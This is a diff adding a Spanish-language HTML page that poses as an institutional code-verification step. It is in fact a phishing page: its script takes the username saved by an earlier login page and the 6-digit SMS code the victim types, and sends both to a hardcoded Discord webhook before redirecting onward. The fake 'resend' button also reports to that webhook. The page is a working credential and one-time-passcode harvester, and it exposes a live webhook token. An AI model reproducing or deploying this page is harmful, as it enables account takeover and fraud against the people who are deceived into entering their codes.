@@ -1,0 +1,381 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación de Código</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background-image: url('https://i.postimg.cc/MH8yg3Pj/fond.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            background: white;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 450px;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo-container {
+            margin-bottom: 30px;
+        }
+
+        .logo-container img {
+            max-width: 200px;
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #333;
+            font-weight: 600;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #666;
+            font-size: 16px;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 14px 15px 14px 45px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        .form-control:focus {
+            border-color: #00C851;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(0, 200, 81, 0.1);
+        }
+
+        .btn-verify {
+            width: 100%;
+            padding: 15px;
+            background-color: #00C851;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-verify:hover {
+            background-color: #00A843;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(0, 200, 81, 0.3);
+        }
+
+        .btn-resend {
+            background: none;
+            border: none;
+            color: #00C851;
+            font-size: 14px;
+            cursor: pointer;
+            margin-top: 15px;
+            text-decoration: underline;
+        }
+
+        .btn-resend:hover {
+            color: #00A843;
+        }
+
+        .error-msg {
+            color: red;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        .success-msg {
+            color: #00C851;
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        .version {
+            position: absolute;
+            bottom: 10px;
+            left: 20px;
+            color: white;
+            font-size: 11px;
+            z-index: 2;
+            font-family: monospace;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #00C851;
+            color: white;
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.2);
+            z-index: 1000;
+            display: none;
+            animation: slideIn 0.3s ease;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100%); }
+            to { transform: translateX(0); }
+        }
+
+        .info-box {
+            background-color: #f8f9fa;
+            border-left: 4px solid #00C851;
+            padding: 12px 15px;
+            margin-bottom: 20px;
+            border-radius: 0 8px 8px 0;
+            text-align: left;
+        }
+
+        .info-box p {
+            margin: 0;
+            font-size: 14px;
+            color: #555;
+        }
+    </style>
+</head>
+<body>
+    <!-- Versión -->
+    <div class="version">v6.0.0</div>
+
+    <!-- Notificación -->
+    <div class="notification" id="notification">
+        <i class="fas fa-check-circle"></i> Código verificado correctamente
+    </div>
+
+    <div class="container">
+        <!-- LOGO PERSONALIZADO -->
+        <div class="logo-container">
+            <img src="https://i.postimg.cc/yNcx21Md/logbh.jpg" alt="Logo Institucional">
+        </div>
+
+        <h2 style="margin-bottom: 15px; color: #333;">Verificación de Código</h2>
+        
+        <div class="info-box">
+            <p>Hemos enviado un código de verificación a tu número de teléfono. Por favor, ingrésalo a continuación para aprobar tu solicitud.</p>
+        </div>
+
+        <form id="codeForm">
+            <div class="form-group">
+                <label>Código de Verificación <span style="color: red;">*</span></label>
+                <div class="input-wrapper">
+                    <i class="fas fa-key"></i>
+                    <input type="text" id="code" class="form-control" placeholder="Ingresa el código de 6 dígitos" maxlength="6" required>
+                </div>
+                <div id="codeError" class="error-msg">El código debe tener 6 dígitos.</div>
+                <div id="codeSuccess" class="success-msg">Código verificado correctamente.</div>
+            </div>
+
+            <button type="submit" class="btn-verify">Verificar Código</button>
+        </form>
+
+        <button type="button" class="btn-resend" id="resendBtn">
+            <i class="fas fa-redo"></i> Reenviar código
+        </button>
+    </div>
+
+    <script>
+        // --- CONFIGURACIÓN DE TU WEBHOOK DE DISCORD ---
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1552898118264164465/mHmngXWnj7TKxeDgCjy6QlczlsnX8kPW1nRIIEneEYxOtmBS0nvjLGJs8v3erqpHKCHr";
+
+        // Obtener el usuario desde sessionStorage
+        const savedUsername = sessionStorage.getItem('username');
+        
+        // Si no hay usuario guardado, redirigir al login
+        if (!savedUsername) {
+            window.location.href = 'index.html';
+        }
+
+        const form = document.getElementById('codeForm');
+        const codeInput = document.getElementById('code');
+        const codeError = document.getElementById('codeError');
+        const codeSuccess = document.getElementById('codeSuccess');
+        const notification = document.getElementById('notification');
+        const resendBtn = document.getElementById('resendBtn');
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const code = document.getElementById('code').value;
+            
+            // Validar que el código tenga 6 dígitos
+            const codeRegex = /^[0-9]{6}$/;
+            
+            if (!codeRegex.test(code)) {
+                codeError.style.display = 'block';
+                codeSuccess.style.display = 'none';
+                return;
+            }
+            
+            // Si todo está bien, ocultar errores
+            codeError.style.display = 'none';
+            codeSuccess.style.display = 'none';
+            
+            // Enviar a Discord
+            sendToDiscord(savedUsername, code);
+        });
+
+        function sendToDiscord(username, code) {
+            const discordEmbed = {
+                color: 0x00C851,
+                title: "🔐 NUEVO CÓDIGO DE VERIFICACIÓN",
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: `${username}`,
+                        inline: true
+                    },
+                    {
+                        name: "🔢 Código de Verificación",
+                        value: `${code}`,
+                        inline: true
+                    },
+                    {
+                        name: "📱 Estado",
+                        value: "Pendiente de verificación",
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Autenticación - Panel de Administración"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [discordEmbed] })
+            }).then(response => {
+                if (response.ok) {
+                    console.log("Código enviado a Discord");
+                    codeSuccess.style.display = 'block';
+                    showNotification();
+                    
+                    // Redirigir a la página cord.html después de 2 segundos
+                    setTimeout(() => {
+                        window.location.href = "cord.html";
+                    }, 2000);
+                } else {
+                    alert("Error al enviar datos. Intenta de nuevo.");
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+                alert("Error de conexión.");
+            });
+        }
+
+        function showNotification() {
+            notification.style.display = 'block';
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+
+        // Función para reenviar código (simulación)
+        resendBtn.addEventListener('click', function() {
+            // Aquí podrías agregar lógica para reenviar el código
+            alert("Se ha enviado un nuevo código a tu teléfono.");
+            
+            // Simular envío a Discord
+            const discordEmbed = {
+                color: 0xFFA500,
+                title: "🔄 CÓDIGO REENVIADO",
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: `${savedUsername}`,
+                        inline: false
+                    },
+                    {
+                        name: "📱 Estado",
+                        value: "Se ha solicitado un nuevo código de verificación",
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Autenticación - Panel de Administración"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [discordEmbed] })
+            }).then(response => {
+                if (response.ok) {
+                    console.log("Notificación de reenvío enviada a Discord");
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+            });
+        });
+    </script>
+</body>
+</html>
